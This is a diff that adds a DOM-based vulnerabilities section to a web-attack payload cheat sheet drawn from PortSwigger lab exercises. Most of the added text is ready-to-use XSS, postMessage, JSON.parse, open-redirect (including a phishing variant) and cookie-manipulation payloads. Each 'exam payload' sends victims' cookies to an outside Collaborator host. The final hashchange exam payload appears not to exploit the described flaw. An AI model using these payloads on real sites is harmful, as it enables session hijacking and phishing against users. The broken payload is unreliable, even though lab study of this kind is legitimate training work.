@@ -24,7 +24,7 @@ topics still to be filled in.
 | 2 | [Cross-Site Scripting](#cross-site-scripting) | Filled |
 | 3 | [Cross-Site Request Forgery (CSRF)](#cross-site-request-forgery-csrf) | TODO |
 | 4 | [Clickjacking](#clickjacking) | Filled |
-| 5 | [DOM-Based Vulnerabilities](#dom-based-vulnerabilities) | TODO |
+| 5 | [DOM-Based Vulnerabilities](#dom-based-vulnerabilities) | Filled |
 | 6 | [Cross-Origin Resource Sharing (CORS)](#cross-origin-resource-sharing-cors) | TODO |
 | 7 | [XML External Entity (XXE) Injection](#xml-external-entity-xxe-injection) | TODO |
 | 8 | [SSRF](#ssrf) | TODO |
@@ -1143,7 +1143,217 @@ Exam payload (official - `formaction` sends the form straight to your exploit se
 
 ## DOM-Based Vulnerabilities {#dom-based-vulnerabilities}
 
-> **TODO** - add DOM-Based Vulnerabilities payloads.
+Payloads collected from PortSwigger Web Security Academy DOM-based vulnerability labs. Each lab below includes the basic proof-of-concept payload and the exam-ready variant with cookie exfiltration.
+
+### Lab: DOM XSS using web messages
+
+**Payloads**
+
+```html
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/" onload="this.contentWindow.postMessage('<img src=x onerror=print()>','*')">
+```
+
+**Exam payload:**
+
+```html
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/" onload="this.contentWindow.postMessage('<img src=x onerror=document.location=\'https://YOUR-COLLABORATOR.oastify.com/?c=\'+document.cookie>','*')">
+```
+
+- The `postMessage` event listener writes `e.data` directly to `innerHTML` without origin verification. Send an `<img>` with `onerror` handler via `postMessage` from an iframe.
+
+**Variants:**
+
+```html
+<!-- SVG alternative -->
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/" onload="this.contentWindow.postMessage('<svg onload=print()>','*')">
+
+<!-- If target checks origin, match it exactly -->
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/" onload="this.contentWindow.postMessage('<img src=x onerror=print()>','https://YOUR-LAB-ID.web-security-academy.net')">
+```
+
+---
+
+### Lab: DOM XSS using web messages and a JavaScript URL
+
+**Payloads**
+
+```html
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/" onload="this.contentWindow.postMessage('javascript:print()//http:','*')">
+```
+
+**Exam payload:**
+
+```html
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/" onload="this.contentWindow.postMessage('javascript:document.location=\'https://YOUR-COLLABORATOR.oastify.com/?c=\'+document.cookie//http:','*')">
+```
+
+- The sink checks for `http:` or `https:` in the message via `indexOf()`. A `javascript:` URL containing `//http:` as a comment bypasses the check. The `//` comments out the rest of the line.
+
+**Alternative bypasses:**
+
+```html
+<!-- Using https: instead -->
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/" onload="this.contentWindow.postMessage('javascript:print()//https:','*')">
+
+<!-- URL-encoded for location= delivery -->
+<script>
+location = 'https://exploit-YOUR-ID.exploit-server.net/exploit?payload=<iframe src="https://YOUR-LAB-ID.web-security-academy.net/" onload="this.contentWindow.postMessage(%27javascript:print()//http:%27,%27*%27)">';
+</script>
+```
+
+---
+
+### Lab: DOM XSS using web messages and JSON.parse
+
+**Payloads**
+
+```html
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/"></iframe>
+<script>
+  onload = function() {
+    frames[0].postMessage('{"type":"load-channel","url":"javascript:print()"}', '*');
+  }
+</script>
+```
+
+**Exam payload:**
+
+```html
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/"></iframe>
+<script>
+  onload = function() {
+    frames[0].postMessage('{"type":"load-channel","url":"javascript:document.location=\'https://YOUR-COLLABORATOR.oastify.com/?c=\'+document.cookie"}', '*');
+  }
+</script>
+```
+
+- The `load-channel` case assigns `d.url` directly to `iframe.src`. Send valid JSON with `type: "load-channel"` and a `javascript:` URL as the `url` value.
+
+---
+
+### Lab: DOM-based open redirection
+
+**Payloads**
+
+```text
+https://YOUR-LAB-ID.web-security-academy.net/post?postId=4&url=https://exploit-YOUR-ID.exploit-server.net/
+```
+
+**Exam payload (chain with XSS on exploit server):**
+
+```text
+https://YOUR-LAB-ID.web-security-academy.net/post?postId=4&url=https://exploit-YOUR-ID.exploit-server.net/?xss=<script>document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie</script>
+```
+
+- The `onclick` handler extracts everything after `url=` via regex and sets `location.href`. No domain validation. Deliver the crafted URL to the victim; when they click "Back to Blog", they redirect to your exploit server.
+
+**Variants:**
+
+```text
+# Hash-based (client-side only, no server log)
+https://YOUR-LAB-ID.web-security-academy.net/post?postId=4#url=https://exploit-YOUR-ID.exploit-server.net/
+
+# Direct phishing page
+https://YOUR-LAB-ID.web-security-academy.net/post?postId=4&url=https://phishing-site.com/login
+```
+
+---
+
+### Lab: DOM-based cookie manipulation
+
+**Payloads**
+
+```html
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/product?productId=1&'><script>print()</script>" onload="if(!window.x)this.src='https://YOUR-LAB-ID.web-security-academy.net/';window.x=1;">
+```
+
+**Exam payload:**
+
+```html
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/product?productId=1&'><script>document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie</script>" onload="if(!window.x)this.src='https://YOUR-LAB-ID.web-security-academy.net/';window.x=1;">
+```
+
+- Two-step exploit: (1) First iframe loads a product page with XSS payload in query string → vulnerable script writes full `window.location` into `lastViewedProduct` cookie. (2) `onload` redirects to home page where the cookie is reflected unsanitized → XSS fires.
+
+**Alternative (from lab instance):**
+
+```html
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/product?productId=2&'><script>print()</script>" onload="if(!window.x)this.src='https://YOUR-LAB-ID.web-security-academy.net/';window.x=1;">
+```
+
+---
+
+### Additional DOM XSS Labs (Quick Reference)
+
+#### Lab: DOM XSS in `document.write` sink using `location.search`
+
+**Payloads**
+
+```html
+"><script>alert(1)</script>
+```
+
+**Exam payload:**
+
+```html
+"><script>document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie</script>
+```
+
+- Input lands inside `img src` attribute in `document.write` — close the attribute and tag with `">`.
+
+---
+
+#### Lab: DOM XSS in `innerHTML` sink using `location.search`
+
+**Payloads**
+
+```html
+<img src=1 onerror=alert(1)>
+```
+
+**Exam payload:**
+
+```html
+<img src=1 onerror="window.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie">
+```
+
+- `innerHTML` never executes `<script>` — always use an event handler such as `onerror`.
+
+---
+
+#### Lab: DOM XSS in jQuery anchor `href` attribute sink using `location.search`
+
+**Payloads**
+
+```javascript
+javascript:alert(document.cookie)
+```
+
+**Exam payload:**
+
+```javascript
+javascript:document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie
+```
+
+- Fires when the victim clicks the back link — `href` is fully attacker-controlled.
+
+---
+
+#### Lab: DOM XSS in jQuery selector sink using `hashchange` event
+
+**Payloads**
+
+```html
+<iframe src="https://TARGET/#" onload="this.src+='<img src=1 onerror=print()>'">
+```
+
+**Exam payload:**
+
+```html
+<iframe src="https://TARGET/#" onload="document.location='https://YOUR-COLLABORATOR.oastify.com/?cookies='+document.cookie">
+```
+
+- The hash must change *after* page load, so the iframe's `onload` appends the payload.
 
 ## Cross-Origin Resource Sharing (CORS) {#cross-origin-resource-sharing-cors}
 
